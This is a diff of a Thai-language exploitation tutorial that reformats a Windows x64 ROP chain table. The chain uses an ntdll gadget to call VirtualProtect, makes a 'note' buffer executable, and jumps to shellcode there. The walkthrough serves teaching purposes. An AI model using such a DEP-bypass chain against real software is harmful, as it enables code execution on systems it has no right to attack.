@@ -124,24 +124,24 @@ $VirtualProtect = [Win.Api]::GetProcAddress($kernel32, "VirtualProtect")
 
 ได้ของครบแล้วก็มาต่อ chain กันครับ คราวนี้ยาวกว่าเดิมหน่อย
 
-```text
- buff      "A" x 40
- +0x28     ntdll+0x8ec2f     pop rax ; pop rdx ; pop rcx ; pop r8 ; pop r9 ; pop r10 ; pop r11 ; ret
- +0x30     0                 rax
- +0x38     0x1000            rdx = dwSize
- +0x40     0x1400766a0       rcx = lpAddress      (note)
- +0x48     0x40              r8  = PAGE_EXECUTE_READWRITE
- +0x50     0x140076890       r9  = lpflOldProtect (note+0x1f0)
- +0x58     0                 r10
- +0x60     0                 r11
- +0x68     0x14000105f       ret                  (Stack Alignment)
- +0x70     VirtualProtect
- +0x78     0x14000126b       add rsp, 0x28 ; ret  <- VirtualProtect จะ ret กลับมาตรงนี้
- +0x80     "B" x 0x28        (Shadow Space)
- +0xa8     0x14000105f       ret                  (Stack Alignment)
- +0xb0     0x1400766a0       note                 <- กระโดดไปหา shellcode!
- +0xb8     0x14000105f       ret
- +0xc0     ExitProcess
+```stack title="ROP Chain"
+buff | "A" x 40
+! +0x28 | ntdll+0x8ec2f | `pop rax ; pop rdx ; pop rcx ; pop r8 ; pop r9 ; pop r10 ; pop r11 ; ret`
++0x30 | 0 | `rax`
++0x38 | 0x1000 | `rdx` = dwSize
++0x40 | 0x1400766a0 | `rcx` = lpAddress (`note`)
++0x48 | 0x40 | `r8` = PAGE_EXECUTE_READWRITE
++0x50 | 0x140076890 | `r9` = lpflOldProtect (`note+0x1f0`)
++0x58 | 0 | `r10`
++0x60 | 0 | `r11`
++0x68 | 0x14000105f | `ret` (Stack Alignment)
+* +0x70 | VirtualProtect
++0x78 | 0x14000126b | `add rsp, 0x28 ; ret` VirtualProtect จะ `ret` กลับมาตรงนี้
++0x80 | "B" x 0x28 | Shadow Space
++0xa8 | 0x14000105f | `ret` (Stack Alignment)
++ +0xb0 | 0x1400766a0 | `note` กระโดดไปหา shellcode!
++0xb8 | 0x14000105f | `ret`
++0xc0 | ExitProcess
 ```
 
 มีอยู่ 2 จุดที่ต่างจาก `ROP` บน Linux ครับ
